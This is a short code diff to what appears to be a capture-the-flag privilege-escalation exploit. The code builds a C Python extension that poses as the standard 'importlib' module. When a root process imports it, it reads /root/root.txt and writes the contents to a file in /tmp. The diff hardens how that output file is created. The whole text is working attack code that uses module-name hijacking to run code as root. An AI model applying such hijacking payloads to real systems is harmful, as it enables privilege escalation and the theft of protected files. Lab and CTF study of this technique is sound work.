@@ -202,6 +202,7 @@ def main() -> None:
 #include <Python.h>
 #include <unistd.h>
 #include <stdio.h>
+#include <fcntl.h>
 
 static struct PyModuleDef module = {
     PyModuleDef_HEAD_INIT, "importlib", NULL, -1, NULL
@@ -210,7 +211,8 @@ static struct PyModuleDef module = {
 PyMODINIT_FUNC PyInit_importlib(void) {
     if (geteuid() == 0) {
         FILE *src = fopen("/root/root.txt", "r");
-        FILE *dst = fopen("/tmp/conversor-root-proof", "w");
+        int fd = open("/tmp/conversor-root-proof", O_WRONLY | O_CREAT | O_EXCL | O_NOFOLLOW, 0600);
+        FILE *dst = (fd >= 0) ? fdopen(fd, "w") : NULL;
         if (dst) {
             fprintf(dst, "euid=%d", geteuid());
             fputc(10, dst);
@@ -220,6 +222,8 @@ PyMODINIT_FUNC PyInit_importlib(void) {
                 fclose(src);
             }
             fclose(dst);
+        } else if (fd >= 0) {
+            close(fd);
         }
     }
     return PyModule_Create(&module);
